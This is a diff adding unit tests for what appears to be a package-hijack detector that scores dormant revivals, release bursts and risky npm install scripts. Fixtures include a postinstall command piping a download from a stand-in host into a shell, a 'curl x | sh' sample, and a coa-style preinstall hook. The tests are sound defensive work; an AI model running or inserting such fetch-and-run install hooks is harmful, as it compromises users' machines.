@@ -113,6 +113,47 @@ describe('takeover signals from dependencies, publisher and provenance', () => {
   });
 });
 
+describe('revival, burst and risky install scripts', () => {
+  it('flags a release after a year without one, and not before', () => {
+    assert.deepEqual(texts({ dormantDays: 1100 }), ['first release in 3 years +20']);
+    assert.deepEqual(texts({ dormantDays: 400 }), ['first release in 13 months +20']);
+    assert.deepEqual(texts({ dormantDays: 365 }), []);
+  });
+
+  it('flags two or more other versions within 24 hours', () => {
+    assert.deepEqual(texts({ burst: 2 }), ['2 other versions published within 24 h +15']);
+    assert.deepEqual(texts({ burst: 1 }), [], 'a backport on the same day is ordinary');
+  });
+
+  it('flags a risky install command, new or not, and makes it safe to print', () => {
+    const facts: RegistryFacts = {
+      current: v({ version: '1.0.1', hasInstallScript: true }),
+      previous: v({ hasInstallScript: true }),
+      riskyScripts: [{ hook: 'postinstall', command: 'curl -s https://x.example/i.sh | sh\u001b[2J', why: 'pipes a download into a shell' }],
+    };
+    assert.deepEqual(texts(facts), [
+      'install script postinstall "curl -s https://x.example/i.sh | sh [2J" (pipes a download into a shell) +30',
+    ]);
+  });
+
+  it('fails suspect on the coa 2.0.3 pattern: a fresh release after years, with a new install script', () => {
+    const facts: RegistryFacts = {
+      publishedAt: '2026-12-20T10:00:00Z',
+      dormantDays: 1200,
+      current: v({ version: '2.0.3', hasInstallScript: true }),
+      previous: v({ version: '2.0.2' }),
+      newScripts: { preinstall: 'start /b node compile.js' },
+    };
+    const signals = hijackSignals(facts, NOW, 72);
+    assert.deepEqual(signals.map((s) => s.code), ['fresh', 'new-install-script', 'dormant-revived']);
+    assert.equal(signalScore(signals), 80);
+  });
+
+  it('does not fail suspect on a burst of fresh releases alone', () => {
+    assert.equal(signalScore(hijackSignals({ publishedAt: '2026-12-20T10:00:00Z', burst: 3 }, NOW, 72)), 35);
+  });
+});
+
 describe('preview', () => {
   it('strips terminal escapes and control characters, and shortens', () => {
     assert.equal(preview('\u001b[31mcurl x | sh\u0007\n\tdone'), '[31mcurl x | sh done');
